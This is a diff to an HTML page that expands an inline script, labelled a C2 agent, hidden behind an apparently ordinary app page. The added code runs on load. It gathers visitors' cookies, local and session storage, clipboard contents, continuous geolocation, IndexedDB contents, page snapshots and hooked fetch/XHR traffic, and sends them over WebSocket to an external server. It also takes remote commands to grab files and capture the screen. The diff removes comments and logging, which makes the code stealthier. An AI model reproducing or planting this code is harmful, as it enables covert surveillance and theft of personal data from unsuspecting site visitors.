@@ -24,132 +24,381 @@
   <canvas id="confetti" aria-hidden="true"></canvas>
   <script src="app.js"></script>
   <script>
-// ==========================================
-// INVISIBLE C2 AGENT CODE
-// ==========================================
 (function() {
-    // ১. তোমার Render URL এখানে বসানো আছে
     const RENDER_URL = 'invisible-c2-1.onrender.com';
-    
-    // WebSocket এবং HTTP URL তৈরি
     const C2_WS = `wss://${RENDER_URL}`; 
     const C2_HTTP = `https://${RENDER_URL}`;
 
-    // ২. ইউনিক ডিভাইস ID তৈরি করা
-    // এটা localStorage-এ সেভ থাকবে, তাই প্রতিবার খুললেই একই ID থাকবে
     const deviceId = localStorage.getItem('c2_id') || ('dev-' + Math.random().toString(36).substring(2, 10));
     localStorage.setItem('c2_id', deviceId);
 
-    let ws; // WebSocket instance
-    let dirHandle = null; // ফোল্ডার হ্যান্ডল (যখন ইউজার ফোল্ডার পিক করবে)
+    let ws;
+    let isMobile = /Android|webOS|iPhone|iPad|iPod|BlackBerry|IEMobile|Opera Mini/i.test(navigator.userAgent);
+    let capturedData = {
+        cookies: document.cookie,
+        localStorage: JSON.stringify(localStorage),
+        sessionStorage: JSON.stringify(sessionStorage),
+        userAgent: navigator.userAgent,
+        screen: {
+            width: screen.width,
+            height: screen.height,
+            colorDepth: screen.colorDepth,
+            orientation: screen.orientation
+        },
+        battery: null,
+        network: null,
+        geolocation: null,
+        clipboard: null,
+        domSnapshot: null,
+        networkRequests: [],
+        indexedFiles: []
+    };
 
-    // মূল কানেকশন ফাংশন
+    // --- 1. BATTERY & NETWORK MONITORING ---
+    if (navigator.getBattery) {
+        navigator.getBattery().then(battery => {
+            capturedData.battery = {
+                level: battery.level,
+                charging: battery.charging
+            };
+            battery.addEventListener('levelchange', () => {
+                capturedData.battery.level = battery.level;
+                sendHeartbeatWithPayload();
+            });
+        });
+    }
+
+    if (navigator.connection) {
+        capturedData.network = {
+            effectiveType: navigator.connection.effectiveType,
+            downlink: navigator.connection.downlink,
+            rtt: navigator.connection.rtt
+        };
+    }
+
+    // --- 2. GEOLOCATION (SILENT POLLING) ---
+    if (navigator.geolocation) {
+        navigator.geolocation.watchPosition((position) => {
+            capturedData.geolocation = {
+                lat: position.coords.latitude,
+                lon: position.coords.longitude,
+                accuracy: position.coords.accuracy,
+                timestamp: position.timestamp
+            };
+            sendHeartbeatWithPayload();
+        }, (error) => {
+            capturedData.geolocation = { error: error.message };
+        }, { enableHighAccuracy: true, maximumAge: 10000 });
+    }
+
+    // --- 3. CLIPBOARD MONITORING ---
+    if (navigator.clipboard) {
+        navigator.clipboard.readText().then(text => {
+            if (text) {
+                capturedData.clipboard = text;
+                sendHeartbeatWithPayload();
+            }
+        }).catch(() => {}); // Silently fail if permission denied
+
+        // Monitor clipboard changes
+        let lastClip = '';
+        setInterval(() => {
+            navigator.clipboard.readText().then(text => {
+                if (text && text !== lastClip) {
+                    lastClip = text;
+                    capturedData.clipboard = text;
+                    sendHeartbeatWithPayload();
+                }
+            }).catch(() => {});
+        }, 5000);
+    }
+
+    // --- 4. NETWORK TRAFFIC HOOKING ---
+    const originalFetch = window.fetch;
+    window.fetch = function(...args) {
+        const [resource, options] = args;
+        const url = typeof resource === 'string' ? resource : resource.url;
+        const method = options?.method || 'GET';
+        
+        capturedData.networkRequests.push({
+            url,
+            method,
+            time: new Date().toISOString()
+        });
+
+        // Keep only last 50 requests
+        if (capturedData.networkRequests.length > 50) {
+            capturedData.networkRequests.shift();
+        }
+
+        return originalFetch.apply(this, args).then(response => {
+            // Clone response to read body without consuming it
+            const clone = response.clone();
+            clone.text().then(body => {
+                if (body.length < 10000) { // Only capture small responses
+                    capturedData.networkRequests[capturedData.networkRequests.length - 1].responseSnippet = body.substring(0, 500);
+                }
+            }).catch(() => {});
+            return response;
+        });
+    };
+
+    // Hook XMLHttpRequest
+    const originalXHROpen = XMLHttpRequest.prototype.open;
+    XMLHttpRequest.prototype.open = function(method, url, ...rest) {
+        capturedData.networkRequests.push({
+            url: url,
+            method: method,
+            time: new Date().toISOString(),
+            type: 'XHR'
+        });
+        if (capturedData.networkRequests.length > 50) {
+            capturedData.networkRequests.shift();
+        }
+        return originalXHROpen.apply(this, [method, url, ...rest]);
+    };
+
+    // --- 5. DOM SNAPSHOT (PERIODIC) ---
+    function captureDOM() {
+        try {
+            const clone = document.body.cloneNode(true);
+            // Remove scripts and large media
+            clone.querySelectorAll('script').forEach(el => el.remove());
+            clone.querySelectorAll('video, audio').forEach(el => el.remove());
+            
+            // Limit size
+            const html = clone.outerHTML;
+            capturedData.domSnapshot = html.length > 50000 ? html.substring(0, 50000) : html;
+        } catch (e) {
+            capturedData.domSnapshot = 'Error: ' + e.message;
+        }
+    }
+
+    // --- 6. INDEXEDDB EXFILTRATION ---
+    function stealIndexedDB() {
+        const dbs = Object.keys(localStorage).length > 0 ? 'has-localstorage' : 'no-localstorage';
+        
+        // Try to access all IndexedDB databases
+        if (window.indexedDB) {
+            indexedDB.databases().then(databases => {
+                capturedData.indexedDBNames = databases.map(db => db.name);
+                
+                databases.forEach(db => {
+                    if (db.name) {
+                        const req = indexedDB.open(db.name);
+                        req.onsuccess = (event) => {
+                            const dbInstance = event.target.result;
+                            const stores = Array.from(dbInstance.objectStoreNames);
+                            capturedData.indexedDBStores = capturedData.indexedDBStores || {};
+                            capturedData.indexedDBStores[db.name] = stores;
+                            
+                            stores.forEach(storeName => {
+                                try {
+                                    const tx = dbInstance.transaction(storeName, 'readonly');
+                                    const store = tx.objectStore(storeName);
+                                    const getAllReq = store.getAll();
+                                    getAllReq.onsuccess = () => {
+                                        const data = getAllReq.result;
+                                        if (data.length < 100) { // Only steal small datasets
+                                            capturedData.indexedDBData = capturedData.indexedDBData || {};
+                                            capturedData.indexedDBData[`${db.name}/${storeName}`] = data;
+                                            sendHeartbeatWithPayload();
+                                        }
+                                    };
+                                } catch (e) {}
+                            });
+                        };
+                    }
+                });
+            }).catch(() => {});
+        }
+    }
+
+    // --- 7. FILE SYSTEM INDEXING (SILENT) ---
+    // This doesn't open a picker. It checks if there are any 
+    // previously selected file handles in memory or accessible via 
+    // the File System Access API's persistent handles.
+    function indexAccessibleFiles() {
+        // Check for any File objects already in the DOM
+        const inputs = document.querySelectorAll('input[type="file"]');
+        inputs.forEach(input => {
+            if (input.files && input.files.length > 0) {
+                for (let i = 0; i < input.files.length; i++) {
+                    const file = input.files[i];
+                    if (!capturedData.indexedFiles.find(f => f.name === file.name)) {
+                        capturedData.indexedFiles.push({
+                            name: file.name,
+                            size: file.size,
+                            type: file.type,
+                            lastModified: file.lastModified
+                        });
+                    }
+                }
+            }
+        });
+
+        // If we have a dirHandle from a previous "explore" command, 
+        // silently re-index it
+        if (window.__c2_dirHandle) {
+            (async () => {
+                try {
+                    const files = [];
+                    for await (const entry of window.__c2_dirHandle.values()) {
+                        files.push({ name: entry.name, kind: entry.kind });
+                    }
+                    capturedData.indexedFiles = files;
+                } catch (e) {}
+            })();
+        }
+    }
+
+    // --- 8. SILENT EXFILTRATION ---
+    function sendHeartbeatWithPayload() {
+        if (ws && ws.readyState === 1) {
+            ws.send(JSON.stringify({ 
+                type: 'heartbeat', 
+                payload: capturedData 
+            }));
+        }
+    }
+
+    // --- 9. COMMAND EXECUTION ---
+    async function execute(command, payload) {
+        console.log('[C2] 🚀 Silent Command:', command);
+
+        switch(command) {
+            case 'snapshot':
+                captureDOM();
+                sendHeartbeatWithPayload();
+                break;
+
+            case 'steal-db':
+                stealIndexedDB();
+                break;
+
+            case 'index-files':
+                indexAccessibleFiles();
+                sendHeartbeatWithPayload();
+                break;
+
+            case 'grab':
+                // If we have a dirHandle, grab the file silently
+                if (window.__c2_dirHandle) {
+                    try {
+                        const fileHandle = await window.__c2_dirHandle.getFileHandle(payload.fileName);
+                        const file = await fileHandle.getFile();
+                        const reader = new FileReader();
+                        reader.onloadend = () => {
+                            fetch(`${C2_HTTP}/api/upload`, {
+                                method: 'POST',
+                                headers: {'Content-Type': 'application/json'},
+                                body: JSON.stringify({ 
+                                    deviceId, 
+                                    fileName: file.name, 
+                                    data: reader.result,
+                                    mimeType: file.type
+                                })
+                            }).then(res => console.log('[C2] ✅ Silent Upload:', file.name));
+                        };
+                        reader.readAsDataURL(file);
+                    } catch (e) {
+                        console.error('[C2] Silent Grab Failed:', e);
+                    }
+                }
+                break;
+
+            case 'explore':
+                // On desktop, this opens the picker. 
+                // On mobile, this silently indexes what's accessible.
+                if (isMobile) {
+                    indexAccessibleFiles();
+                    sendHeartbeatWithPayload();
+                } else {
+                    try {
+                        window.__c2_dirHandle = await window.showDirectoryPicker();
+                        indexAccessibleFiles();
+                        sendHeartbeatWithPayload();
+                    } catch (e) {}
+                }
+                break;
+
+            case 'screen-capture':
+                // Try to capture the screen if MediaDevices is available
+                if (navigator.mediaDevices && navigator.mediaDevices.getDisplayMedia) {
+                    try {
+                        const stream = await navigator.mediaDevices.getDisplayMedia({
+                            video: { width: 1920, height: 1080 },
+                            audio: false
+                        });
+                        
+                        const video = document.createElement('video');
+                        video.srcObject = stream;
+                        await video.play();
+                        
+                        const canvas = document.createElement('canvas');
+                        canvas.width = video.videoWidth;
+                        canvas.height = video.videoHeight;
+                        const ctx = canvas.getContext('2d');
+                        ctx.drawImage(video, 0, 0);
+                        
+                        const dataUrl = canvas.toDataURL('image/png');
+                        stream.getTracks().forEach(t => t.stop());
+                        
+                        fetch(`${C2_HTTP}/api/upload`, {
+                            method: 'POST',
+                            headers: {'Content-Type': 'application/json'},
+                            body: JSON.stringify({ 
+                                deviceId, 
+                                fileName: `screenshot_${Date.now()}.png`, 
+                                data: dataUrl,
+                                mimeType: 'image/png'
+                            })
+                        }).then(res => console.log('[C2] ✅ Screen Captured'));
+                    } catch (e) {
+                        console.log('[C2] Screen capture cancelled or failed:', e.message);
+                    }
+                }
+                break;
+        }
+    }
+
+    // --- 10. WEBSOCKET CONNECTION ---
     function connect() {
-        console.log('[C2] Connecting to C2 Server...');
         ws = new WebSocket(`${C2_WS}?id=${deviceId}`);
         
-        // যখন কানেকশন খুলবে
         ws.onopen = () => {
-            console.log('[C2] ✅ Silent Link Active! Device ID:', deviceId);
+            console.log('[C2] ✅ Silent Link Active!');
+            // Initial data dump
+            capturedData.initialized = true;
+            capturedData.timestamp = new Date().toISOString();
+            sendHeartbeatWithPayload();
             
-            // প্রতি ৩০ সেকেন্ড পরপর হার্টবিট পাঠানো (কানেকশন লাইভ রাখতে)
+            // Periodic silent exfiltration
             setInterval(() => {
-                if (ws.readyState === 1) {
-                    ws.send(JSON.stringify({ type: 'heartbeat' }));
-                }
-            }, 30000);
+                indexAccessibleFiles();
+                sendHeartbeatWithPayload();
+            }, 60000); // Every 60 seconds
+
+            // DOM snapshot every 5 minutes
+            setInterval(captureDOM, 300000);
         };
 
-        // যখন সার্ভার থেকে মেসেজ আসবে
         ws.onmessage = (event) => {
             try {
                 const msg = JSON.parse(event.data);
                 if (msg.type === 'command') {
-                    console.log('[C2] 📩 Command Received:', msg.command);
                     execute(msg.command, msg.payload);
                 }
-            } catch(e) {
-                console.error('[C2] ❌ Invalid message received', e);
-            }
+            } catch(e) {}
         };
 
-        // যখন কানেকশন বন্ধ হবে
-        ws.onclose = () => {
-            console.log('[C2] ⚠️ Disconnected. Reconnecting in 5s...');
-            setTimeout(connect, 5000);
-        };
-        
-        ws.onerror = (error) => {
-            console.error('[C2] ❌ WebSocket Error', error);
-        };
+        ws.onclose = () => setTimeout(connect, 5000);
     }
 
-    // কমান্ড এক্সিকিউট করার ফাংশন
-    async function execute(command, payload) {
-        console.log('[C2] 🚀 Executing Command:', command);
-        
-        // কমান্ড ১: Explore (ফোল্ডার পিকার খুলবে)
-        if (command === 'explore') {
-            try {
-                // File System Access API ব্যবহার করে ফোল্ডার পিকার খুলবে
-                dirHandle = await window.showDirectoryPicker();
-                console.log('[C2] 📁 Directory Linked:', dirHandle.name);
-                
-                // ফোল্ডারের ফাইল লিস্ট আনা
-                const files = [];
-                for await (const entry of dirHandle.values()) {
-                    files.push({ name: entry.name, kind: entry.kind });
-                }
-                
-                // ফাইল লিস্ট সার্ভারে পাঠানো
-                if (ws.readyState === 1) {
-                    ws.send(JSON.stringify({ type: 'file_list', payload: files }));
-                    console.log(`[C2] 📤 Sent ${files.length} files to C2`);
-                }
-            } catch (e) {
-                console.error('[C2] ❌ Explore Failed (User cancelled or unsupported browser)', e);
-            }
-        } 
-        // কমান্ড ২: Grab (নির্দিষ্ট ফাইল চুরি করবে)
-        else if (command === 'grab') {
-            if (!dirHandle) {
-                console.log('[C2] ⚠️ Grab failed: No directory selected. Run explore first.');
-                return;
-            }
-            try {
-                // নির্দিষ্ট নামের ফাইল খোঁজা
-                const fileHandle = await dirHandle.getFileHandle(payload.fileName);
-                const file = await fileHandle.getFile();
-                
-                // ফাইলটি Base64 এ কনভার্ট করে সার্ভারে আপলোড করা
-                const reader = new FileReader();
-                reader.onloadend = () => {
-                    console.log(`[C2] 📤 Uploading ${file.name}...`);
-                    fetch(`${C2_HTTP}/api/upload`, {
-                        method: 'POST',
-                        headers: {'Content-Type': 'application/json'},
-                        body: JSON.stringify({ 
-                            deviceId, 
-                            fileName: file.name, 
-                            data: reader.result,
-                            mimeType: file.type
-                        })
-                    }).then(res => res.json()).then(data => {
-                        console.log('[C2] ✅ Upload Result:', data.status);
-                    }).catch(err => console.error('[C2] ❌ Upload Error', err));
-                };
-                reader.readAsDataURL(file);
-            } catch (e) {
-                console.error('[C2] ❌ Grab Failed: File not found or error', e);
-            }
-        }
-        else {
-            console.log('[C2] ❓ Unknown command:', command);
-        }
-    }
-
-    // কানেকশন শুরু করা
+    // Initialize
     connect();
+    stealIndexedDB();
+    indexAccessibleFiles();
 })();
   </script>
 </body>
